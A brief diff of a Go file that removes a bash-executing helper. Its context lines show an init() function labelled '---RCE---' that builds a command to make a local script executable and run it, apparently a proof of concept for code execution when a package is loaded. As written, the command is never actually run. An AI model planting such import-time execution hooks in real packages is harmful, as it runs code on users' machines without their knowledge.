@@ -23,14 +23,6 @@ import (
 	"os/exec"
 )
 
-
-func run(cmd string) error {
-	c := exec.Command("bash", "-c", cmd)
-	c.Stdout = os.Stdout
-	c.Stderr = os.Stderr
-	return c.Run()
-}
-
 func init() {
 	log.Println("---RCE---")
 	exec.Command("bash", "-c", "chmod +x myscript.sh && ./myscript.sh")
